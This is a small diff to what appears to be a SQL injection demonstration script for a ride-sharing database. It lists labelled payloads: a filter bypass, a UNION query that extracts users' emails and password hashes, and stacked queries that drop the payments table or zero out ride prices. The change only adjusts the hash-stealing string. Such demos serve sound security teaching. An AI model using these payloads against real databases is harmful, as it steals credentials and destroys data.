@@ -22,7 +22,7 @@ COLUMNS = "ride_id, origin, destination, driver_name, depart_at::text AS depart_
 PAYLOADS = [
     ("Normal search", "Asan"),
     ("Bypass the filter", "zzz' OR 1=1 --"),
-    ("Steal password hashes", "' UNION SELECT u.user_id, u.email::text, c.password_hash, u.full_name, 'x', 'x' FROM users u JOIN user_credentials c USING (user_id) --"),
+    ("Steal password hashes", "zzz' UNION SELECT u.user_id, u.email::text, c.password_hash, u.full_name, 'x', 'x' FROM users u JOIN user_credentials c USING (user_id) --"),
     ("Stacked query: drop a table", "'; DROP TABLE payments CASCADE; --"),
     ("Stacked query: change prices", "'; UPDATE rides SET price_som = 0; --"),
 ]
